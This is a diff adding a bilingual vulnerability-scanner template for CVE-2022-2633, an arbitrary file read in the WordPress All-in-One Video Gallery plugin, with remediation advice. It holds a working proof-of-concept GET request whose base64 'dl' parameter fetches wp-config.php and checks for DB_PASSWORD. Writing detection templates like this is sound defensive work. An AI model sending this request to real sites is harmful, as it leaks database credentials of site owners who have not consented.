@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-wp-allinonevideo-fileread
+CVEId: "CVE-2022-2633"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/wp-content/plugins/all-in-one-video-gallery/public/video.php?dl=d3AtY29uZmlnLnBocA=="
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "dl 非数字时被 base64 解码作为文件路径，读取 wp-config.php"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      DB_PASSWORD
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: WP插件All-in-One Video Gallery
+Lang:
+  - php
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WordPress All-in-One Video Gallery video.php 任意文件读取漏洞
+    Description: |
+      WordPress All-in-One Video Gallery 插件 <= 2.6.0 的 video.php 在 dl 参数非数字时将其 base64 解码为文件路径直接下载，可读取 wp-config.php。
+      判定依据：wp-config.php 必含 DB_PASSWORD 定义，命中即证明任意读取。
+      已知边界：下载以附件形式返回时仍匹配 body。
+    Solution: |
+      升级插件至 2.6.1 及以上；对 dl 参数做类型校验。
+  en:
+    Name: WP All-in-One Video Gallery video.php Arbitrary File Read
+    Description: |
+      In All-in-One Video Gallery <= 2.6.0, a non-numeric dl parameter is base64-decoded into a file path, allowing download of wp-config.php. Detection: wp-config.php always defines DB_PASSWORD.
+      Known limits: attachment responses still match body.
+    Solution: |
+      Upgrade the plugin to 2.6.1+; validate the dl parameter.
